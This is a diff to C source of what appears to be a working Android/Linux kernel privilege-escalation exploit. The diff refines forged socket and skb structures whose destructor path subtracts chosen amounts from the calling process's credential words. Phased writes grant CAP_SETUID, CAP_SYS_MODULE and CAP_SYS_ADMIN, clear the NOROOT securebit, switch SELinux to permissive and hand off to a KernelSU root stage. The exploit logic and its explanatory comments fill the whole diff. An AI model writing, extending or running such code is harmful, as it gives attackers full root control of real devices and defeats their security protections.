@@ -18,6 +18,7 @@
 #include <string.h>
 #include <sys/socket.h>
 #include <sys/mman.h>
+#include <sys/prctl.h>
 #include <sys/stat.h>
 #include <sys/syscall.h>
 #include <sys/types.h>
@@ -230,18 +231,29 @@ static void build_safe_skb_common(void)
 
 /*
  * sock_rfree path with a fake sock/proto.  sock_rfree also calls
- * sk_mem_uncharge(), which dereferences sk->sk_prot->memory_allocated.
- * Setting that pointer to target and using truesize=1 MiB makes
- * __sk_mem_reclaim subtract exactly 256 (one quantum) from target.
+ * sk_mem_uncharge(), which dereferences sk->sk_prot->memory_allocated and
+ * sk->sk_prot->per_cpu_fw_alloc.  The per-cpu pointer must be a real
+ * __percpu address (the engine adds the slide), or __sk_mem_reduce_allocated
+ * dereferences a bogus TPIDR_EL1+0 address and faults.
+ *
+ * With forward_alloc=1 MiB and truesize=0x1000, sk_mem_reclaim passes
+ * amount = (0x100000 + 0x1000) >> 12 = 257 to __sk_mem_reduce_allocated.
+ * Starting from a zero per-cpu counter that adds -257 to the target, which
+ * turns a zero capability word into 0xfffffffffffffeff (CAP_SETUID set), and
+ * 0x8000c0 into 0x7fffbf for the bounding set.  Two sacrificial writes to a
+ * scratch word first reset the per-cpu counter to zero regardless of its
+ * current value.
  */
-static void build_safe_rfree_write(unsigned long target)
+static void build_safe_rfree_write_amt(unsigned long target,
+				       unsigned long pages)
 {
 	size_t foff = KP_UDS_HEADER_LEN + KP_OFF_FAKE_SKB;
 	size_t soff = KP_UDS_HEADER_LEN + KP_OFF_FAKE_SOCK;
 	size_t poff = KP_UDS_HEADER_LEN + KP_OFF_FAKE_PROTO;
+	unsigned long truesize = pages > 256 ? (pages - 256) << 12 : 0;
 
 	build_safe_skb_common();
-	pl_put_u32(foff + KP_OFF_SKB_TRUESIZE, 0x100000U);
+	pl_put_u32(foff + KP_OFF_SKB_TRUESIZE, (uint32_t)truesize);
 	pl_put_u64(foff + KP_OFF_SKB_SK, g_B + KP_OFF_FAKE_SOCK);
 	pl_put_u64(foff + KP_OFF_SKB_DESTRUCTOR,
 		   KP_SOCK_RFREE_JT + g_slide);
@@ -249,6 +261,13 @@ static void build_safe_rfree_write(unsigned long target)
 	pl_put_u32(soff + KP_OFF_SOCK_RMEM_ALLOC, 0x100000U);
 	pl_put_u32(soff + KP_OFF_SOCK_SK_FORWARD_ALLOC, 0x100000U);
 	pl_put_u64(poff + KP_OFF_PROTO_MEMORY_ALLOCATED, target);
+	pl_put_u64(poff + KP_OFF_PROTO_PER_CPU_FW_ALLOC,
+		   KP_TCP_MEMORY_PER_CPU_FW_ALLOC + g_slide);
+}
+
+static void build_safe_rfree_write(unsigned long target)
+{
+	build_safe_rfree_write_amt(target, 257);
 }
 
 /*
@@ -280,21 +299,55 @@ static int read_selinux_enforce(void)
 	return rc;
 }
 
-static int read_self_capeff(unsigned long long *out)
+static int read_self_caps(unsigned long long *prm, unsigned long long *eff,
+			  unsigned long long *bnd)
 {
 	FILE *f = fopen("/proc/self/status", "r");
 	char line[512];
-	unsigned long long v = 0;
+	unsigned long long p = 0, e = 0, b = 0;
 	if (!f)
 		return -1;
 	while (fgets(line, sizeof(line), f)) {
-		if (!strncmp(line, "CapEff:", 7)) {
-			(void)sscanf(line + 7, "%llx", &v);
-			break;
-		}
+		if (!strncmp(line, "CapPrm:", 7))
+			(void)sscanf(line + 7, "%llx", &p);
+		else if (!strncmp(line, "CapEff:", 7))
+			(void)sscanf(line + 7, "%llx", &e);
+		else if (!strncmp(line, "CapBnd:", 7))
+			(void)sscanf(line + 7, "%llx", &b);
 	}
 	fclose(f);
-	*out = v;
+	*prm = p;
+	*eff = e;
+	*bnd = b;
+	return 0;
+}
+
+static int read_self_cap_word(unsigned int off, unsigned long long *out)
+{
+	unsigned long long p = 0, e = 0, b = 0, inh = 0;
+	FILE *f;
+	char line[512];
+
+	if (off == KP_OFF_CRED_CAP_INH) {
+		f = fopen("/proc/self/status", "r");
+		if (!f)
+			return -1;
+		while (fgets(line, sizeof(line), f)) {
+			if (!strncmp(line, "CapInh:", 7))
+				(void)sscanf(line + 7, "%llx", &inh);
+		}
+		fclose(f);
+		*out = inh;
+		return 0;
+	}
+	if (read_self_caps(&p, &e, &b))
+		return -1;
+	if (off == KP_OFF_CRED_CAP_EFF)
+		*out = e;
+	else if (off == KP_OFF_CRED_CAP_PRM)
+		*out = p;
+	else
+		*out = b;
 	return 0;
 }
 
@@ -976,18 +1029,21 @@ int kernel_params_complete(void)
 	       KP_CRED_REQ_BYTES != 0 &&
 	       KP_PREPARE_CREDS_CALLSITE_OFF != 0 &&
 	       KP_PREPARE_CREDS != 0 &&
+	       KP_TCP_MEMORY_PER_CPU_FW_ALLOC != 0 &&
 	       KP_SOCK_RFREE_JT != 0 && KP_SOCK_WFREE_JT != 0 &&
 	       KP_SELINUX_STATE != 0 &&
 	       KP_OFF_CRED_UID != 0 &&
 	       KP_OFF_CRED_GID != 0 && KP_OFF_CRED_EUID != 0 &&
 	       KP_OFF_CRED_EGID != 0 && KP_OFF_CRED_FSUID != 0 &&
 	       KP_OFF_CRED_FSGID != 0 && KP_OFF_CRED_CAP_PRM != 0 &&
-	       KP_OFF_CRED_CAP_EFF != 0 &&
+	       KP_OFF_CRED_CAP_EFF != 0 && KP_OFF_CRED_CAP_BSET != 0 &&
+	       KP_OFF_CRED_CAP_INH != 0 && KP_OFF_CRED_SECUREBITS != 0 &&
 	       KP_OFF_SOCK_RMEM_ALLOC != 0 &&
 	       KP_OFF_SOCK_SK_PROT != 0 &&
 	       KP_OFF_SOCK_SK_FORWARD_ALLOC != 0 &&
 	       KP_OFF_SOCK_SK_WMEM_ALLOC != 0 &&
 	       KP_OFF_PROTO_MEMORY_ALLOCATED != 0 &&
+	       KP_OFF_PROTO_PER_CPU_FW_ALLOC != 0 &&
 	       KP_OFF_SKB_SK != 0 && KP_OFF_SKB_DESTRUCTOR != 0 &&
 	       KP_OFF_SKB_TRUESIZE != 0 && KP_OFF_SKB_USERS != 0 &&
 	       KP_OFF_SKB_HEAD != 0 && KP_OFF_SKB_END != 0 &&
@@ -1311,7 +1367,6 @@ int uar466_engine_main(int argc, char **argv)
 				int count;
 			} pages[NT];
 			unsigned long selinux = KP_SELINUX_STATE + safe_slide;
-			unsigned long long capv = 0;
 			int npages = 0, full_pages = 0, mapped = 0, p, q, kk, w;
 			int cap_tries = 0, selinux_ok = 0;
 			if (!g_cred) {
@@ -1386,110 +1441,389 @@ int uar466_engine_main(int argc, char **argv)
 				int resprays = 0, oracle_hits = 0, closed_kk;
 				int sent = 0;
 				unsigned long Q;
-				int gi;
+				int gi, all_ok = 1;
+				int phase;
 
-				/* --- CAP write: only on a PFN-verified UDS page --- */
-				for (;;) {
-					int pg_i = -1;
-					if (cap_tries >= 48 || resprays > 1000)
+				/*
+				 * The rfree write adds -pages to the target and
+				 * resets the shared tcp per-cpu reserve to zero
+				 * only when it actually fires.  A close does not
+				 * always hit a socket that carries the stale
+				 * pinfo, so each phase keeps closing children
+				 * until the observed capability word changes
+				 * (or the retry budget runs out):
+				 *
+				 *   0: CapEff  -257 (probe + write)
+				 *   1: CapEff  -384 only if bit 7 is still clear
+				 *   2: CapPrm  -257
+				 *   3: CapPrm  -384 only if bit 7 is still clear
+				 *   4: CapBnd  -257
+				 *
+				 * Once phase 0 fires, the per-cpu reserve is zero,
+				 * so 2 and 4 subtract exactly 257.  A zero 64-bit
+				 * cap word becomes 0xfffffffffffffeff; CapBnd
+				 * 0x8000c0 becomes 0x7fffbf, keeping CAP_SETUID,
+				 * CAP_SYS_MODULE and CAP_SYS_ADMIN across exec.
+				 */
+				for (phase = 0; phase < 6;) {
+					unsigned int off = phase <= 1
+						? KP_OFF_CRED_CAP_EFF
+						: (phase <= 3
+						   ? KP_OFF_CRED_CAP_PRM
+						   : (phase == 4
+							      ? KP_OFF_CRED_CAP_BSET
+							      : KP_OFF_CRED_CAP_INH));
+					unsigned long amt =
+						(phase == 1 || phase == 3)
+							? 384 : 257;
+					unsigned long long cur0;
+					int changed = 0, step_tries = 0;
+
+					if (read_self_cap_word(off, &cur0)) {
+						fprintf(stderr,
+							"[SAFE] cannot read caps\n");
+						fflush(stderr);
+						all_ok = 0;
 						break;
-					for (p = 0; p < npages; p++) {
-						int has = 0;
-						if (!oracle_has(pages[p].page))
-							continue;
-						for (i = 0; i < made && !has; i++) {
-							if (!g_map_addr[i] ||
-							    (g_map_addr[i] & ~KP_BASE_MASK) !=
-							    pages[p].page)
-								continue;
-							for (kk = 0; kk < NCH; kk++)
-								if (ch[i][kk] >= 0) {
-									has = 1;
-									break;
-								}
-						}
-						if (has) {
-							pg_i = p;
-							break;
-						}
 					}
-					if (pg_i < 0) {
-						resprays++;
+					for (;;) {
+						int pg_i = -1;
+						if (step_tries >= 48 ||
+						    resprays > 3000)
+							break;
+						for (p = 0; p < npages; p++) {
+							int has = 0;
+							if (!oracle_has(
+								    pages[p].page))
+								continue;
+							for (i = 0;
+							     i < made && !has;
+							     i++) {
+								if (!g_map_addr[i] ||
+								    (g_map_addr[i] &
+								     ~KP_BASE_MASK) !=
+									    pages[p].page)
+									continue;
+								for (kk = 0;
+								     kk < NCH;
+								     kk++)
+									if (ch[i][kk] >=
+									    0) {
+										has = 1;
+										break;
+									}
+							}
+							if (has) {
+								pg_i = p;
+								break;
+							}
+						}
+						if (pg_i < 0) {
+							resprays++;
+							oracle_discard();
+							sent = uds_send_all(
+								g_pl);
+							oracle_collect_for_spray();
+							if ((resprays & 15) == 0) {
+								fprintf(stderr,
+									"[O] respray=%d oracle=%d sent=%d\n",
+									resprays,
+									g_oracle_n,
+									sent);
+								fflush(stderr);
+							}
+							usleep(20000);
+							continue;
+						}
+						Q = pages[pg_i].page;
+						g_B = Q;
+						build_safe_rfree_write_amt(
+							g_cred + off, amt);
 						oracle_discard();
 						sent = uds_send_all(g_pl);
 						oracle_collect_for_spray();
-						if ((resprays & 15) == 0) {
-							fprintf(stderr,
-								"[O] respray=%d oracle=%d sent=%d\n",
-								resprays, g_oracle_n,
-								sent);
-							fflush(stderr);
-						}
-						usleep(20000);
-						continue;
-					}
-					Q = pages[pg_i].page;
-					g_B = Q;
-					build_safe_rfree_write(g_cred +
-							       KP_OFF_CRED_CAP_EFF);
-					oracle_discard();
-					sent = uds_send_all(g_pl);
-					oracle_collect_for_spray();
-					if (!oracle_has(Q)) {
-						resprays++;
-						continue;
-					}
-					oracle_hits++;
-					gi = -1;
-					for (i = 0; i < made && gi < 0; i++) {
-						if (!g_map_addr[i] ||
-						    (g_map_addr[i] & ~KP_BASE_MASK) != Q)
+						if (!oracle_has(Q)) {
+							resprays++;
 							continue;
-						for (kk = 0; kk < NCH; kk++)
-							if (ch[i][kk] >= 0) {
-								gi = i;
+						}
+						oracle_hits++;
+						gi = -1;
+						for (i = 0;
+						     i < made && gi < 0;
+						     i++) {
+							if (!g_map_addr[i] ||
+							    (g_map_addr[i] &
+							     ~KP_BASE_MASK) != Q)
+								continue;
+							for (kk = 0;
+							     kk < NCH; kk++)
+								if (ch[i][kk] >=
+								    0) {
+									gi = i;
+									break;
+								}
+						}
+						if (gi < 0)
+							continue;
+						closed_kk = 0;
+						for (kk = 0;
+						     kk < NCH &&
+						     closed_kk < 4 && !changed;
+						     kk++) {
+							int fd = ch[gi][kk];
+							unsigned long long cur1;
+							if (fd < 0)
+								continue;
+							ch[gi][kk] = -1;
+							closed_kk++;
+							cap_tries++;
+							step_tries++;
+							close_via_thread(fd,
+									 0);
+							for (w = 0; w < 5;
+							     w++) {
+								usleep(20000);
+								if (read_self_cap_word(
+									    off,
+									    &cur1))
+									break;
+								if (cur1 !=
+								    cur0) {
+									changed = 1;
+									break;
+								}
+							}
+						}
+						fprintf(stderr,
+							"[O] phase=%d off=%x amt=%lu verified=%lx oracle=%d sent=%d closed=%d changed=%d\n",
+							phase, off, amt, Q,
+							g_oracle_n, sent,
+							closed_kk, changed);
+						fflush(stderr);
+						if (changed)
+							break;
+					}
+					if (!changed) {
+						fprintf(stderr,
+							"[SAFE] phase %d write missed verified pages\n",
+							phase);
+						fflush(stderr);
+						all_ok = 0;
+						break;
+					}
+					{
+						unsigned long long cur1;
+						if (read_self_cap_word(off,
+								       &cur1)) {
+							all_ok = 0;
+							break;
+						}
+						fprintf(stderr,
+							"[SAFE] phase=%d %s=%llx\n",
+							phase,
+							off == KP_OFF_CRED_CAP_EFF
+								? "cap_eff"
+								: (off ==
+									   KP_OFF_CRED_CAP_PRM
+								   ? "cap_prm"
+								   : (off ==
+									      KP_OFF_CRED_CAP_BSET
+									  ? "cap_bset"
+									  : "cap_inh")),
+							cur1);
+						fflush(stderr);
+						if (phase == 0 || phase == 1) {
+							if (cur1 & 0x80ULL)
+								phase = 2;
+							else if (phase == 0)
+								phase = 1;
+							else {
+								all_ok = 0;
 								break;
 							}
-					}
-					if (gi < 0)
-						continue;
-					closed_kk = 0;
-					for (kk = 0; kk < NCH && closed_kk < 3 && !capv;
-					     kk++) {
-						int fd = ch[gi][kk];
-						if (fd < 0)
-							continue;
-						ch[gi][kk] = -1;
-						closed_kk++;
-						cap_tries++;
-						close_via_thread(fd, 0);
-						for (w = 0; w < 5; w++) {
-							usleep(20000);
-							if (read_self_capeff(&capv) == 0 &&
-							    capv)
+						} else if (phase == 2 ||
+							   phase == 3) {
+							if (cur1 & 0x80ULL)
+								phase = 4;
+							else if (phase == 2)
+								phase = 3;
+							else {
+								all_ok = 0;
 								break;
+							}
+						} else if (phase == 4) {
+							phase = 5;
+						} else {
+							phase = 6;
 						}
 					}
-					fprintf(stderr,
-						"[O] verified %lx oracle=%d sent=%d closed=%d cap=%llx\n",
-						Q, g_oracle_n, sent, closed_kk,
-						capv);
-					fflush(stderr);
-					if (capv)
-						break;
 				}
-				fprintf(stderr,
-					"[SAFE] cap_eff=%llx after %d attempts, verified=%d resprays=%d (uid=%d)\n",
-					capv, cap_tries, oracle_hits, resprays, getuid());
-				fflush(stderr);
-				if (!capv) {
+				if (all_ok) {
+					unsigned long long prm1, eff1, bnd1;
+					unsigned long long need =
+						(1ULL << 1) | (1ULL << 7) |
+						(1ULL << 16) | (1ULL << 21);
+					if (read_self_caps(&prm1, &eff1,
+							   &bnd1) == 0)
+						fprintf(stderr,
+							"[SAFE] cap_eff=%llx cap_prm=%llx cap_bset=%llx after %d attempts, verified=%d resprays=%d (uid=%d)\n",
+							eff1, prm1, bnd1,
+							cap_tries, oracle_hits,
+							resprays, getuid());
+					else
+						all_ok = 0;
+					fflush(stderr);
+					if (all_ok &&
+					    ((eff1 & 0x80ULL) == 0 ||
+					     (prm1 & 0x80ULL) == 0 ||
+					     (bnd1 & need) != need)) {
+						fprintf(stderr,
+							"[SAFE] capability mask incomplete\n");
+						fflush(stderr);
+						all_ok = 0;
+					}
+				}
+				if (!all_ok) {
 					fprintf(stderr,
-						"[SAFE] cap write missed verified pages\n");
+						"[SAFE] capability writes failed\n");
 					fflush(stderr);
 					sleep(300);
 					return 1;
 				}
 				resprays = 0;
+
+				/*
+				 * Clear SECBIT_NOROOT (bit 0) in cred->securebits.
+				 * Android starts with securebits 0x2f; the locked
+				 * NOROOT bit makes handle_privileged_root() skip
+				 * rebuilding capabilities at execve even for uid 0.
+				 * The wfree write subtracts 1 from the 32-bit word,
+				 * so 0x2f becomes 0x2e and bit 0 clears without a
+				 * borrow into cap_inheritable.
+				 */
+				if ((prctl(PR_GET_SECUREBITS, 0, 0, 0, 0) & 1) != 0) {
+					int sb_ok = 0;
+					unsigned long sb_target =
+						g_cred + KP_OFF_CRED_SECUREBITS;
+
+					for (;;) {
+						int pg_i = -1;
+						int self_tries = 0;
+						if (resprays > 240)
+							break;
+						for (p = 0; p < npages; p++) {
+							int has = 0;
+							if (!oracle_has(pages[p].page))
+								continue;
+							for (i = 0;
+							     i < made && !has;
+							     i++) {
+								if (!g_map_addr[i] ||
+								    (g_map_addr[i] &
+								     ~KP_BASE_MASK) !=
+									    pages[p].page)
+									continue;
+								for (kk = 0;
+								     kk < NCH;
+								     kk++)
+									if (ch[i][kk] >=
+									    0) {
+										has = 1;
+										break;
+									}
+							}
+							if (has) {
+								pg_i = p;
+								break;
+							}
+						}
+						if (pg_i < 0) {
+							resprays++;
+							oracle_discard();
+							sent = uds_send_all(
+								g_pl);
+							oracle_collect_for_spray();
+							usleep(20000);
+							continue;
+						}
+						Q = pages[pg_i].page;
+						g_B = Q;
+						build_safe_wfree_write(
+							sb_target);
+						oracle_discard();
+						sent = uds_send_all(g_pl);
+						oracle_collect_for_spray();
+						if (!oracle_has(Q)) {
+							resprays++;
+							continue;
+						}
+						gi = -1;
+						for (i = 0;
+						     i < made && gi < 0;
+						     i++) {
+							if (!g_map_addr[i] ||
+							    (g_map_addr[i] &
+							     ~KP_BASE_MASK) != Q)
+								continue;
+							for (kk = 0;
+							     kk < NCH;
+							     kk++)
+								if (ch[i][kk] >=
+								    0) {
+									gi = i;
+									break;
+								}
+						}
+						if (gi < 0)
+							continue;
+						for (kk = 0;
+						     kk < NCH &&
+						     self_tries < 4 && !sb_ok;
+						     kk++) {
+							int fd = ch[gi][kk];
+							if (fd < 0)
+								continue;
+							ch[gi][kk] = -1;
+							self_tries++;
+							close_via_thread(fd,
+									 0);
+							for (w = 0; w < 5;
+							     w++) {
+								long sb;
+								usleep(20000);
+								sb = prctl(
+									PR_GET_SECUREBITS,
+									0,
+									0, 0, 0);
+								if (sb >= 0 &&
+								    (sb & 1) == 0) {
+									sb_ok = 1;
+									break;
+								}
+							}
+						}
+						fprintf(stderr,
+							"[O] securebits verified=%lx oracle=%d sent=%d ok=%d\n",
+							Q, g_oracle_n, sent,
+							sb_ok);
+						fflush(stderr);
+						if (sb_ok)
+							break;
+					}
+					if (!sb_ok) {
+						fprintf(stderr,
+							"[SAFE] securebits write did not land\n");
+						fflush(stderr);
+						sleep(300);
+						return 1;
+					}
+					fprintf(stderr,
+						"[SAFE] securebits=%lx\n",
+						(unsigned long)prctl(
+							PR_GET_SECUREBITS,
+							0, 0, 0, 0));
+					fflush(stderr);
+				}
 
 				/* --- SELinux write: only on a PFN-verified page --- */
 				for (;;) {
@@ -1585,17 +1919,21 @@ int uar466_engine_main(int argc, char **argv)
 				sleep(300);
 				return 1;
 			}
-			fprintf(stderr,
-				"[SAFE] selinux permissive (uid=%d) cap_eff=%llx\n",
-				getuid(), capv);
-			fflush(stderr);
+			{
+				unsigned long long prm1 = 0, eff1 = 0, bnd1 = 0;
+				(void)read_self_caps(&prm1, &eff1, &bnd1);
+				fprintf(stderr,
+					"[SAFE] selinux permissive (uid=%d) cap_eff=%llx cap_prm=%llx cap_bset=%llx\n",
+					getuid(), eff1, prm1, bnd1);
+				fflush(stderr);
+			}
 			/*
 			 * The template injects an execve into ueventd and serves a
 			 * root_payload over a local socket.  This project already
-			 * owns a real endgame: the planted cred is uid 0 with the
-			 * capability set execve grants, so a worker runs the shared
-			 * KernelSU late-load stage directly.  Returns only on
-			 * failure.
+			 * owns a real endgame: the live cred now has CAP_SETUID,
+			 * so setuid(0) gives uid 0 and the bounding set grants the
+			 * capabilities execve keeps (the KernelSU stage runs in a
+			 * worker).  Returns only on failure.
 			 */
 			uar466_endgame(g_cred, safe_slide);
 			fprintf(stderr, "[SAFE] endgame failed\n");
